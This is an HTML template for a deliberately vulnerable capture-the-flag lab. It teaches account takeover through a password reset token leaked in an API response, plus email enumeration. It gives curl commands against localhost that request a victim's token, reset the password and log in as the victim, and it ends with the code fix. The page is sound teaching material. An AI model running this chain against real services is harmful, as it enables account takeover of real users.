@@ -1,0 +1,169 @@
+{% extends "base.html" %}
+{% block content %}
+<div class="container">
+
+  <nav>
+    <a href="/" class="active">Lab</a>
+    <a href="/docs">API Docs</a>
+  </nav>
+
+  <div class="hero">
+    <h1>Password Reset Token Leaked in API Response</h1>
+    <p class="sub">
+      A Critical pentest finding. The password reset endpoint returns the plaintext token
+      in the JSON response body — any attacker who knows a victim's email can fully take
+      over their account with zero victim interaction.
+    </p>
+  </div>
+
+  <!-- context card -->
+  <div class="card">
+    <h2>Real-World Context</h2>
+    <div class="severity-badge">⚠ Critical · Account Takeover</div>
+    <p style="font-size:0.9rem; margin-bottom:0.75rem;">
+      During a pentest of Acme Corp's web application, the security team sent a password
+      reset request and inspected the raw API response. Instead of a generic confirmation
+      message, the response contained the actual <code>reset_token</code> field — the
+      same token that was supposed to be sent only to the account owner's inbox.
+    </p>
+    <p style="font-size:0.9rem; color:var(--muted);">
+      Source: <a href="https://onsecurity.io/article/pentest-files-account-takeover-via-password-reset-token-disclosure/" target="_blank">onsecurity.io — Pentest Files: Account Takeover via Password Reset Token Disclosure</a>
+    </p>
+  </div>
+
+  <!-- the bug -->
+  <div class="card">
+    <h2>The Vulnerable Response</h2>
+    <p style="font-size:0.875rem; margin-bottom:0.5rem;">
+      <span class="vuln">BUG</span> &nbsp;
+      <code>POST /api/auth/request-password-reset</code> returns:
+    </p>
+    <pre>{
+  "message":    "If that email is registered, a reset link has been sent.",
+  "reset_token": "xK9mP2vQrL8nWjT5yH3bC..."  <span class="highlight">← should NEVER appear here</span>
+}</pre>
+    <p style="font-size:0.875rem; color:var(--muted);">
+      The token should only travel to the account owner's email inbox. Returning it here
+      collapses the entire security model of the password reset flow.
+    </p>
+  </div>
+
+  <!-- side finding -->
+  <div class="card">
+    <h2>Bonus Finding — Username Enumeration</h2>
+    <p style="font-size:0.875rem; margin-bottom:0.5rem;">
+      The endpoint also leaks whether an email is registered:
+    </p>
+    <pre><span class="dim"># Registered email → token in response</span>
+{ "message": "...", "reset_token": "abc..." }
+
+<span class="dim"># Unregistered email → no token field</span>
+{ "message": "..." }</pre>
+    <p style="font-size:0.875rem; color:var(--muted);">
+      Even without exploiting the main bug, an attacker can silently enumerate valid accounts
+      by checking for the presence of the <code>reset_token</code> field.
+    </p>
+  </div>
+
+  <!-- attack steps -->
+  <div class="card">
+    <h2>Attack Chain — Reproduce It</h2>
+    <p style="font-size:0.875rem; margin-bottom:1rem; color:var(--muted);">
+      You are the attacker. Your session token is pre-seeded. Target: <code>victim@acmecorp.lab</code>
+    </p>
+
+    <ol class="steps">
+      <li>
+        <div>
+          <strong>Request a password reset for the victim</strong>
+          <p>The token that should go to the victim's email arrives in your response instead.</p>
+          <pre>curl -s -X POST http://localhost:5021/api/auth/request-password-reset \
+  -H "Content-Type: application/json" \
+  -d '{"email": "victim@acmecorp.lab"}' | python3 -m json.tool</pre>
+          <p><span class="note">Note</span> &nbsp; Copy the <code>reset_token</code> value from the response.</p>
+        </div>
+      </li>
+
+      <li>
+        <div>
+          <strong>Use the token to set a new password</strong>
+          <p>Paste the token from step 1. You'll receive a session token for the victim's account.</p>
+          <pre>curl -s -X POST http://localhost:5021/api/auth/reset-password \
+  -H "Content-Type: application/json" \
+  -d '{
+    "email":        "victim@acmecorp.lab",
+    "token":        "&lt;PASTE_TOKEN_HERE&gt;",
+    "new_password": "pwned123"
+  }' | python3 -m json.tool</pre>
+          <p><span class="note">Note</span> &nbsp; Copy the <code>session_token</code> from the response.</p>
+        </div>
+      </li>
+
+      <li>
+        <div>
+          <strong>Authenticate as the victim — capture the flag</strong>
+          <p>Use the session token to call <code>/api/auth/me</code>. The flag is in the response.</p>
+          <pre>curl -s http://localhost:5021/api/auth/me \
+  -H "Authorization: Bearer &lt;SESSION_TOKEN&gt;" | python3 -m json.tool</pre>
+        </div>
+      </li>
+    </ol>
+  </div>
+
+  <!-- credentials -->
+  <div class="card">
+    <h2>Lab Accounts</h2>
+    <table>
+      <thead>
+        <tr><th>Role</th><th>Email</th><th>Username</th><th>Notes</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>Attacker (you)</td>
+          <td><code>attacker@acmecorp.lab</code></td>
+          <td>attacker</td>
+          <td>pre-seeded session token below</td>
+        </tr>
+        <tr>
+          <td>Victim</td>
+          <td><code>victim@acmecorp.lab</code></td>
+          <td>alice</td>
+          <td>flag holder</td>
+        </tr>
+        <tr>
+          <td>Admin</td>
+          <td><code>admin@acmecorp.lab</code></td>
+          <td>admin</td>
+          <td>out of scope</td>
+        </tr>
+      </tbody>
+    </table>
+    <pre style="margin-top:1rem;">Attacker session:
+Bearer attacker-session-aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa</pre>
+  </div>
+
+  <!-- the fix -->
+  <div class="card">
+    <h2>The Fix</h2>
+    <p style="font-size:0.875rem; margin-bottom:0.75rem;">
+      Remove the <code>reset_token</code> field from the API response entirely.
+      The token must only travel to the account owner's email:
+    </p>
+    <pre><span class="dim"># ✗ vulnerable</span>
+return jsonify({
+    "message":    "If that email is registered, a reset link has been sent.",
+    "reset_token": token,   <span class="highlight">← delete this line</span>
+})
+
+<span class="dim"># ✓ correct</span>
+return jsonify({
+    "message": "If that email is registered, a reset link has been sent.",
+})</pre>
+    <p style="font-size:0.875rem; color:var(--muted); margin-top:0.75rem;">
+      Additionally: implement rate limiting on this endpoint and use short token TTLs
+      (15–30 minutes) to limit the blast radius of any future token exposure.
+    </p>
+  </div>
+
+</div>
+{% endblock %}
